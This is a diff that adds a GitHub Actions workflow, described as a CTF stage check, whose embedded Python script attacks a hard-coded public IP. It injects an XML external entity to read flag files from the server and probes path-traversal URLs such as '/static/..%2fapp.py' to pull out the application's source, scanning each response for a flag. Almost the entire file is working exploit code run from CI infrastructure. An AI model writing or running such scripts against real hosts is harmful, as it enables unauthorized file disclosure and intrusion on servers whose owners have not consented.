@@ -1,0 +1,57 @@
+name: Meridian CTF Stage30 bounded file and source check
+on:
+  push:
+    paths:
+      - '.github/workflows/meridian-stage30.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  file-check:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: Run limited XXE and HTTP-source checks with sanitized output
+        run: |
+          python3 - <<'PY'
+          import json,re,time,urllib.request,urllib.error,hashlib
+          BASE="http://89.108.127.99:8097"
+          DTD=b'<!DOCTYPE m:ClearingEnvelope SYSTEM "file:///app/private/clearing.dtd">'
+          FLAG=re.compile(rb'CTF365\{[^}\r\n]{1,250}\}')
+          def req(path,body=None):
+              r=urllib.request.Request(BASE+path,data=body,headers={'User-Agent':'Meridian-Stage30-CTF/1.0',**({'Content-Type':'application/xml'} if body is not None else {})})
+              try:
+                  with urllib.request.urlopen(r,timeout=18) as z:status,data,ctype=z.status,z.read(110000),z.headers.get('Content-Type','')
+              except urllib.error.HTTPError as z:status,data,ctype=z.code,z.read(110000),z.headers.get('Content-Type','')
+              m=FLAG.search(data)
+              if m:print('REAL_FLAG_FOUND',m.group(0).decode('utf-8','replace'),flush=True)
+              try:obj=json.loads(data)
+              except ValueError:obj={}
+              return status,obj,data,ctype
+          status,_,xml,_=req('/api/documents/CLR-2610-071.xml')
+          if status!=200 or DTD not in xml or b'&footer;' not in xml:
+              print('Original unavailable',status);raise SystemExit(2)
+          filepaths=[
+              '/app/flag.txt','/flag.txt','/app/private/flag.txt',
+              '/run/secrets/flag.txt','/tmp/flag.txt','/home/ctf/flag.txt'
+          ]
+          for path in filepaths:
+              time.sleep(13)
+              new=b'<!DOCTYPE m:ClearingEnvelope SYSTEM "file:///app/private/clearing.dtd" [<!ENTITY probe SYSTEM "file://'+path.encode()+b'">]>'
+              body=xml.replace(DTD,new,1).replace(b'&footer;',b'&probe;',1)
+              status,obj,raw,ctype=req('/api/imports/preview',body)
+              nar=obj.get('narrative','')
+              nonempty=isinstance(nar,str) and bool(nar.strip())
+              print('XXE',path,status,'narrative_length',len(nar) if isinstance(nar,str) else 0,'nonempty',nonempty,'detail',str(obj.get('detail') or '')[:85],flush=True)
+              if status==429 or FLAG.search(raw):
+                  print('STOP',status);raise SystemExit(0)
+          paths=['/app.py','/static/../app.py','/static/%2e%2e/app.py','/static/..%2fapp.py','/static/%2e%2e%2fapp.py']
+          for path in paths:
+              time.sleep(13)
+              status,obj,raw,ctype=req(path)
+              print('HTTP_SOURCE_CHECK',path,status,'bytes',len(raw),'content_type',ctype[:65],
+                    'python_like',raw.startswith((b'from flask',b'import ',b'#!/usr/bin/env python')),
+                    'digest_sha256_prefix',hashlib.sha256(raw).hexdigest()[:14],flush=True)
+              if status==429 or FLAG.search(raw):
+                  print('STOP',status);break
+          PY
